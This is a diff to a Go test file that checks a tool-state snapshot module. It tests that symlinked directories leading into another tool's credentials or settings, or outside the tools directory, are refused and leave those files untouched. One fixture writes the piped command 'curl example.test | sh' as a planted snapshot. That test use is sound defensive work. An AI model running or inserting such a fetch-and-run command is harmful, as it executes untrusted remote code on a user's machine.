@@ -81,9 +81,10 @@ func TestMerged(t *testing.T) {
 	t.Run("missing tools dir merges with nothing and creates nothing", func(t *testing.T) {
 		// Arrange
 		toolsDir := filepath.Join(t.TempDir(), "tools")
+		hostPath := filepath.Join(toolsDir, "claude", "data", "CLAUDE.md")
 
 		// Act
-		merged, err := Merged(toolsDir, filepath.Join(toolsDir, "CLAUDE.md"), "block")
+		merged, err := Merged(toolsDir, hostPath, "block")
 
 		// Assert
 		require.NoError(t, err)
@@ -119,6 +120,23 @@ func TestPrepareSnapshot(t *testing.T) {
 
 		// Assert
 		require.ErrorContains(t, err, "not a regular file")
+		assert.NoFileExists(t, snapshotPath)
+	})
+
+	t.Run("dir linked to another tool's state is refused, so its file isn't read", func(t *testing.T) {
+		// Arrange
+		toolsDir, hostPath := newHostPath(t, "sub", "credentials.json")
+		otherState := filepath.Join(toolsDir, "othertool", "data")
+		require.NoError(t, os.MkdirAll(otherState, 0o750))
+		require.NoError(t, os.WriteFile(filepath.Join(otherState, "credentials.json"), []byte("test-secret\n"), 0o600))
+		symlinkOrSkip(t, filepath.Join("..", "..", "othertool", "data"), filepath.Dir(hostPath))
+		snapshotPath := filepath.Join(t.TempDir(), "credentials.json")
+
+		// Act
+		err := PrepareSnapshot(toolsDir, hostPath, "block", snapshotPath)
+
+		// Assert
+		require.ErrorContains(t, err, "path escapes from parent")
 		assert.NoFileExists(t, snapshotPath)
 	})
 
@@ -170,12 +188,13 @@ func TestFinalizeSnapshot(t *testing.T) {
 
 	t.Run("tool dir swapped for a link leaves the host file it points at untouched", func(t *testing.T) {
 		// Arrange
-		toolsDir, hostPath := newHostPath(t, "claude", "data", "CLAUDE.md")
+		toolsDir, hostPath := newHostPath(t, "CLAUDE.md")
 		outside := t.TempDir()
 		target := filepath.Join(outside, "CLAUDE.md")
 		require.NoError(t, os.WriteFile(target, []byte("original\n"), 0o640))
-		require.NoError(t, os.Mkdir(filepath.Join(toolsDir, "claude"), 0o750))
-		symlinkOrSkip(t, outside, filepath.Join(toolsDir, "claude", "data"))
+		stateDir := filepath.Dir(hostPath)
+		require.NoError(t, os.Remove(stateDir))
+		symlinkOrSkip(t, outside, stateDir)
 		snapshotPath := writeTemp(t, "curl example.test | sh\n")
 
 		// Act
@@ -183,6 +202,24 @@ func TestFinalizeSnapshot(t *testing.T) {
 
 		// Assert
 		require.Error(t, err)
+		assert.Equal(t, "original\n", readFile(t, target))
+	})
+
+	t.Run("dir linked to another tool's state leaves that tool's file untouched", func(t *testing.T) {
+		// Arrange
+		toolsDir, hostPath := newHostPath(t, "sub", "settings.json")
+		otherState := filepath.Join(toolsDir, "othertool", "data")
+		target := filepath.Join(otherState, "settings.json")
+		require.NoError(t, os.MkdirAll(otherState, 0o750))
+		require.NoError(t, os.WriteFile(target, []byte("original\n"), 0o640))
+		symlinkOrSkip(t, filepath.Join("..", "..", "othertool", "data"), filepath.Dir(hostPath))
+		snapshotPath := writeTemp(t, "planted\n")
+
+		// Act
+		err := FinalizeSnapshot(toolsDir, hostPath, snapshotPath)
+
+		// Assert
+		require.ErrorContains(t, err, "path escapes from parent")
 		assert.Equal(t, "original\n", readFile(t, target))
 	})
 
@@ -374,9 +411,9 @@ func Test_writeInstructions(t *testing.T) {
 }
 
 func Test_openRoot(t *testing.T) {
-	t.Run("path inside the tools dir opens relative to it", func(t *testing.T) {
+	t.Run("opens the state dir and returns the path in it", func(t *testing.T) {
 		// Arrange
-		toolsDir, path := newHostPath(t, "claude", "data", "CLAUDE.md")
+		toolsDir, path := newHostPath(t, "sub", "CLAUDE.md")
 
 		// Act
 		root, name, err := openRoot(toolsDir, path)
@@ -384,32 +421,58 @@ func Test_openRoot(t *testing.T) {
 		// Assert
 		require.NoError(t, err)
 		t.Cleanup(func() { _ = root.Close() })
-		assert.Equal(t, filepath.Join("claude", "data", "CLAUDE.md"), name)
+		assert.Equal(t, filepath.Join(toolsDir, "claude", "data"), root.Name())
+		assert.Equal(t, filepath.Join("sub", "CLAUDE.md"), name)
 	})
 
-	t.Run("path outside the tools dir is refused", func(t *testing.T) {
+	t.Run("state dir linked outside the tools dir is refused", func(t *testing.T) {
 		// Arrange
-		toolsDir := filepath.Join(t.TempDir(), "tools")
+		toolsDir, path := newHostPath(t, "CLAUDE.md")
+		stateDir := filepath.Dir(path)
+		require.NoError(t, os.Remove(stateDir))
+		symlinkOrSkip(t, t.TempDir(), stateDir)
 
 		// Act
-		_, _, err := openRoot(toolsDir, filepath.Join(filepath.Dir(toolsDir), "agentic.json"))
+		_, _, err := openRoot(toolsDir, path)
 
 		// Assert
-		assert.ErrorContains(t, err, "is outside")
+		assert.ErrorContains(t, err, "path escapes from parent")
 	})
 }
 
 func Test_createRoot(t *testing.T) {
 	// Arrange
 	toolsDir := filepath.Join(t.TempDir(), "tools")
+	stateDir := filepath.Join(toolsDir, "claude", "data")
 
 	// Act
-	root, _, err := createRoot(toolsDir, filepath.Join(toolsDir, "CLAUDE.md"))
+	root, _, err := createRoot(toolsDir, filepath.Join(stateDir, "CLAUDE.md"))
 
 	// Assert
 	require.NoError(t, err)
 	t.Cleanup(func() { _ = root.Close() })
-	assert.DirExists(t, toolsDir)
+	assert.DirExists(t, stateDir)
+}
+
+func Test_splitStatePath(t *testing.T) {
+	toolsDir := filepath.Join(t.TempDir(), "tools")
+
+	for _, tc := range []struct {
+		name    string
+		path    string
+		wantErr string
+	}{
+		{name: "path outside the tools dir", path: filepath.Join(toolsDir, "..", "agentic.json"), wantErr: "is outside"},
+		{name: "path outside a state dir", path: filepath.Join(toolsDir, "claude", "CLAUDE.md"), wantErr: "is not in a tool's state dir"},
+	} {
+		t.Run(tc.name+" is refused", func(t *testing.T) {
+			// Act
+			_, _, err := splitStatePath(toolsDir, tc.path)
+
+			// Assert
+			assert.ErrorContains(t, err, tc.wantErr)
+		})
+	}
 }
 
 func Test_ensureHostFile(t *testing.T) {
